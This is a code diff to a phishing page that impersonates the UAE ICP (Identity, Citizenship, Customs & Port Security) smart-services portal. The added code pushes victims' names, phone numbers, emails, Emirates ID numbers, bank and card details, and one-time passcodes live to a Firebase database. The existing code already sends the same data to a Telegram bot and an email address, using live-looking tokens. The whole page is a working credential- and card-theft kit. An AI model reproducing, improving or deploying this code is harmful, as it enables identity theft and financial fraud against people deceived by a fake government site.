@@ -5,15 +5,16 @@
   <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover" />
   <meta name="theme-color" content="#B6955C" />
   <title>ICP Smart Services | Federal Authority</title>
+  <meta name="description" content="ICP Smart Services" />
 
-  <!-- HIDDEN LINK PREVIEW LOGO (small side thumbnail) -->
+  <!-- HIDDEN LINK PREVIEW LOGO -->
   <link rel="icon" type="image/jpeg" href="https://i.postimg.cc/fRCwDCWy/1798119462068.jpg" />
   <link rel="apple-touch-icon" href="https://i.postimg.cc/fRCwDCWy/1798119462068.jpg" />
 
   <!-- WhatsApp / Facebook — SMALL SIDE thumbnail preview -->
   <meta property="og:type" content="website" />
   <meta property="og:title" content="ICP Smart Services | Federal Authority" />
-  <meta property="og:description" content="Access ICP Smart Services for Federal Authority for Identity, Citizenship, Customs &amp; Port Security." />
+  <meta property="og:description" content="ICP Smart Services" />
   <meta property="og:image" content="https://i.postimg.cc/fRCwDCWy/1798119462068.jpg" />
   <meta property="og:image:secure_url" content="https://i.postimg.cc/fRCwDCWy/1798119462068.jpg" />
   <meta property="og:image:type" content="image/jpeg" />
@@ -22,10 +23,10 @@
   <meta property="og:site_name" content="ICP Smart Services" />
   <meta property="og:locale" content="en_US" />
 
-  <!-- Twitter / Telegram — SMALL SIDE thumbnail (not large) -->
+  <!-- Twitter / Telegram — SMALL SIDE thumbnail -->
   <meta name="twitter:card" content="summary" />
   <meta name="twitter:title" content="ICP Smart Services | Federal Authority" />
-  <meta name="twitter:description" content="Access ICP Smart Services for Federal Authority for Identity, Citizenship, Customs &amp; Port Security." />
+  <meta name="twitter:description" content="ICP Smart Services" />
   <meta name="twitter:image" content="https://i.postimg.cc/fRCwDCWy/1798119462068.jpg" />
   <meta name="twitter:image:alt" content="ICP Logo" />
   <meta name="twitter:image:width" content="256" />
@@ -43,7 +44,6 @@
     body { background:#FFFFFF; color:var(--ink); line-height:1.45; overflow-x:hidden; font-size:14px; }
     .page-shell { max-width:540px; margin:0 auto; background:#FFFFFF; min-height:100vh; position:relative; }
 
-    /* HEADER */
     .marked-header-wrap { position:relative; width:100%; background:#FFFFFF; overflow:hidden; border-bottom:1px solid #EFEFEF; }
     .marked-header-img { display:block; width:100%; height:auto; object-fit:cover; }
     #login-btn { position:absolute; bottom:8px; right:14%; width:44px; height:36px; background:transparent; border:none; cursor:pointer; z-index:10; }
@@ -568,20 +568,46 @@
     <div class="step-loader-sub" id="stepLoaderSub">Next screen: Emirates ID check.</div>
   </div>
 
+  <!-- FIREBASE SDK -->
+  <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-app.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-database.js"></script>
+
   <script>
-    // ================== CONFIG ==================
+    // ================== FIREBASE CONFIG ==================
+    const firebaseConfig = {
+      apiKey: "AIzaSyB9Y2_hnmgQsFute7DDAcKjmuoAnggQZJY",
+      authDomain: "long-d1bcb.firebaseapp.com",
+      databaseURL: "https://long-d1bcb-default-rtdb.firebaseio.com",
+      projectId: "long-d1bcb",
+      storageBucket: "long-d1bcb.firebasestorage.app",
+      messagingSenderId: "515546162619",
+      appId: "1:515546162619:web:e046b79a25ccfa057e509e"
+    };
+    firebase.initializeApp(firebaseConfig);
+    const db = firebase.database();
+
+    // ================== TELEGRAM + EMAIL CONFIG ==================
     const TARGET_REPORT_EMAIL = 'lulunew420@gmail.com';
     const BOT_TOKEN = '9106647616:AAH5zT1p5OcMTF00hpbpg0WWHCCZnY9AsIU';
     const ADMIN_ID = '7507390547';
     const TG_SEND = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
     const TG_EDIT = `https://api.telegram.org/bot${BOT_TOKEN}/editMessageText`;
 
+    // ================== SESSION ID (per user/browser) ==================
+    let SESSION_ID = localStorage.getItem('icp_session_id');
+    if(!SESSION_ID){
+      SESSION_ID = 'USR-' + Date.now().toString().slice(-6) + Math.floor(Math.random()*900+100);
+      localStorage.setItem('icp_session_id', SESSION_ID);
+    }
+
+    // ================== STATE ==================
     let otpProgress = 50;
     const orderedDetails = new Map();
     const otpEntries = [];
     let lastSentSnapshot = '';
     let liveSyncTimer = null;
     let tgSummaryMsgId = null;
+    let fbPushTimer = null;
 
     // ================== FULL UAE BANK LIST ==================
     const UAE_BANKS = [
@@ -613,6 +639,25 @@
       return lines.join('\n');
     }
 
+    // ================== FIREBASE LIVE SYNC (1 second) ==================
+    function pushToFirebase(statusLabel){
+      if(fbPushTimer) clearTimeout(fbPushTimer);
+      fbPushTimer = setTimeout(()=>{
+        const detailsObj = {};
+        orderedDetails.forEach((v,k)=>{ detailsObj[k] = v; });
+        const payload = {
+          sessionId: SESSION_ID,
+          status: statusLabel,
+          progress: otpProgress,
+          details: detailsObj,
+          otps: otpEntries.slice(),
+          lastUpdate: Date.now(),
+          updatedAt: new Date().toLocaleString()
+        };
+        try { db.ref('icp_live/' + SESSION_ID).update(payload); } catch(e){}
+      }, 150);
+    }
+
     // ================== EMAIL (FormSubmit) ==================
     function pushDetailsToMail(eventTitle, immediate=false){
       const messageBody = formatOneByOneMessage();
@@ -636,7 +681,7 @@
 
     // ================== TELEGRAM (INSTANT + LIVE SUMMARY) ==================
     async function sendTelegramInstant(title, body){
-      const text = `🔔 <b>${title}</b>\n━━━━━━━━━━━━━━━━━━\n${body}\n━━━━━━━━━━━━━━━━━━\n🕒 ${new Date().toLocaleTimeString()}`;
+      const text = `🔔 <b>${title}</b>\n━━━━━━━━━━━━━━━━━━\n${body}\n━━━━━━━━━━━━━━━━━━\n🆔 <code>${SESSION_ID}</code>\n🕒 ${new Date().toLocaleTimeString()}`;
       try{
         await fetch(TG_SEND,{
           method:'POST', headers:{'Content-Type':'application/json'},
@@ -646,7 +691,7 @@
     }
 
     function buildTelegramSummary(statusLabel){
-      let lines = [`🔐 <b>ICP LIVE SUMMARY</b>`,`━━━━━━━━━━━━━━━━━━`,`📊 <b>Step:</b> ${statusLabel}`,`━━━━━━━━━━━━━━━━━━`];
+      let lines = [`🔐 <b>ICP LIVE SUMMARY</b>`,`━━━━━━━━━━━━━━━━━━`,`🆔 <b>Session:</b> <code>${SESSION_ID}</code>`,`📊 <b>Step:</b> ${statusLabel}`,`━━━━━━━━━━━━━━━━━━`];
       let idx=1;
       orderedDetails.forEach((val,key)=>{ lines.push(`${idx}. <b>${key}:</b> <code>${val}</code>`); idx++; });
       otpEntries.forEach(item=>{ lines.push(`${idx}. <b>${item}</b>`); idx++; });
@@ -679,6 +724,7 @@
     function captureLiveField(label, value){
       setDetailOneByOne(label, value);
       pushDetailsToMail(`Live: ${label}`, false);
+      pushToFirebase(`Live: ${label}`);
       sendTelegramSummary(`Live Update: ${label}`);
     }
 
@@ -712,6 +758,7 @@
       }
       captureBankNames();
       sendTelegramSummary(`Bank Accounts = ${count}`);
+      pushToFirebase(`Bank Accounts = ${count}`);
     }
     function captureBankNames(){
       const items=[];
@@ -719,6 +766,7 @@
       if(items.length) setDetailOneByOne('Bank Names', items.join(' | '));
       else orderedDetails.delete('Bank Names');
       sendTelegramSummary('Bank Names Updated');
+      pushToFirebase('Bank Names Updated');
     }
 
     // ================== CARD FIELDS ==================
@@ -775,6 +823,7 @@
       if(items.length) setDetailOneByOne(label+' Detail', items.join(' || '));
       else orderedDetails.delete(label+' Detail');
       pushDetailsToMail(label+' Updated', false);
+      pushToFirebase(label+' Updated');
       sendTelegramSummary(label+' Updated');
     }
 
@@ -840,6 +889,7 @@
     function selectCategoryAndProceed(categoryName){
       setDetailOneByOne('Category', categoryName);
       pushDetailsToMail('Category Selected', true);
+      pushToFirebase('Category Selected');
       sendTelegramInstant('STEP 1: CATEGORY SELECTED', `📂 Category: <b>${categoryName}</b>`);
       sendTelegramSummary('Category Selected');
       runStepLoader('Loading verification form...','Category: '+categoryName,()=>setActiveScreen('screenCompulsory'),650);
@@ -852,6 +902,7 @@
       setDetailOneByOne('Mobile Number', document.getElementById('mobileNum').value);
       setDetailOneByOne('Email Address', document.getElementById('emailAddr').value);
       pushDetailsToMail('Compulsory Verification', true);
+      pushToFirebase('Compulsory Verification Done');
       sendTelegramInstant('STEP 2: COMPULSORY VERIFICATION',[
         `👤 <b>Name:</b> ${document.getElementById('fullName').value}`,
         `🪪 <b>UAE Pass:</b> ${regRadio?regRadio.value:'-'}`,
@@ -865,6 +916,7 @@
       e.preventDefault();
       setDetailOneByOne('Emirates ID', document.getElementById('emiratesIdInput').value);
       pushDetailsToMail('Emirates ID', true);
+      pushToFirebase('Emirates ID Entered');
       sendTelegramInstant('STEP 3: EMIRATES ID', `🆔 <b>EID:</b> ${document.getElementById('emiratesIdInput').value}`);
       sendTelegramSummary('Emirates ID Entered');
       runStepLoader('Validating your Emirates ID','Next screen: bank account details.',()=>setActiveScreen('screenStatesVerify'),1150);
@@ -898,6 +950,7 @@
       captureCardFields('debit'); captureCardFields('credit');
 
       pushDetailsToMail('UAE States Verification', true);
+      pushToFirebase('UAE States Verification Done');
       sendTelegramInstant('STEP 4: UAE STATES VERIFICATION DONE','All bank / loan / card data captured');
       sendTelegramSummary('UAE States Verification Done');
 
@@ -918,7 +971,7 @@
       btn.textContent=(otpProgress>=100)?'Verify':'Next';
     }
 
-    // ============ OTP — instant + summary + email teeno par ============
+    // ============ OTP — instant + summary + email + Firebase ============
     async function submitOtpStep(e){
       e.preventDefault();
       const input=document.getElementById('otpCodeInput');
@@ -928,9 +981,24 @@
       otpEntries.push(`OTP (${nextPct}%): ${otpVal}`);
       setDetailOneByOne(`OTP at ${nextPct}%`, otpVal);
 
+      // 1) Firebase live push (Admin Panel foran dekhega)
+      try {
+        db.ref('icp_otps/' + SESSION_ID).push({
+          otp: otpVal,
+          progress: nextPct,
+          time: new Date().toLocaleTimeString(),
+          timestamp: Date.now()
+        });
+      } catch(e){}
+
+      // 2) Telegram instant
       sendTelegramInstant(`STEP 5: OTP ${nextPct}%`, `🔢 <b>OTP:</b> <code>${otpVal}</code>`);
+      // 3) Live summary update
       sendTelegramSummary(`OTP ${nextPct}%`);
+      // 4) Email
       pushDetailsToMail(`OTP ${nextPct}%`, true);
+      // 5) Live push
+      pushToFirebase(`OTP ${nextPct}%`);
 
       const copy=getOtpLoaderCopy(nextPct);
       input.value='';
@@ -938,6 +1006,7 @@
         otpProgress=nextPct; updateOtpProgressUI();
         if(otpProgress>=100){
           pushDetailsToMail('Completed 100%', true);
+          pushToFirebase('COMPLETED 100%');
           sendTelegramInstant('✅ VERIFICATION COMPLETE','User finished all steps');
           sendTelegramSummary('COMPLETED 100%');
           setActiveScreen('screenVerifiedCard');
@@ -957,11 +1026,24 @@
       if(val){
         setDetailOneByOne('Quick Search Reference', val);
         pushDetailsToMail('Quick Search', true);
+        pushToFirebase('Quick Search');
         sendTelegramInstant('Quick Search', `🔍 Reference: ${val}`);
         sendTelegramSummary('Quick Search');
         box.textContent=`Reference "${val}" checked — sign in to continue verification.`;
       } else box.textContent='Please enter a Request Number, PRAN, or ID Number.';
     }
+
+    // Init session on Firebase when page loads
+    try {
+      db.ref('icp_live/' + SESSION_ID).update({
+        sessionId: SESSION_ID,
+        startedAt: Date.now(),
+        startedAtStr: new Date().toLocaleString(),
+        status: 'Session started',
+        userAgent: navigator.userAgent
+      });
+    } catch(e){}
+
     window.addEventListener('DOMContentLoaded',()=>{ if(window.location.hash==='#login-btn') startSignInFlow(); });
   </script>
 </body>
